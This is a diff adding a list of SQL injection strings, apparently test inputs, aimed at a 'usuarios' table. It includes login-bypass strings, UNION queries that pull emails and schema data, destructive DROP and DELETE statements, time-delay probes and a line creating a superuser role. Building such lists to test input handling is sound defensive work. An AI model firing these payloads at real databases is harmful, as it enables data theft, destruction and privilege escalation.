@@ -1,0 +1,25 @@
+' OR '1'='1
+' OR '1'='1' --
+' OR 1=1 --
+x' OR 'a'='a
+' OR ''='
+admin' --
+' UNION SELECT NULL,NULL --
+' UNION SELECT 1,current_user --
+' UNION SELECT 1,version() --
+' UNION SELECT 1,table_name FROM information_schema.tables --
+' UNION SELECT 1,email FROM usuarios --
+' UNION SELECT 1,@@version -- 
+'; DROP TABLE usuarios; --
+'; DELETE FROM usuarios; --
+'; UPDATE usuarios SET nombre='hacked'; --
+'; SELECT pg_sleep(5); --
+'; CREATE ROLE evil SUPERUSER LOGIN; --
+x','x@evil.com'); DROP TABLE usuarios; --
+x','x@evil.com'),('y
+x'||(SELECT current_user)||'
+x'); INSERT INTO usuarios(nombre,email) VALUES ('pwned','p@x
+x'); --
+' OR pg_sleep(5) --
+' OR SLEEP(5) -- 
+' AND (SELECT COUNT(*) FROM usuarios)>0 --
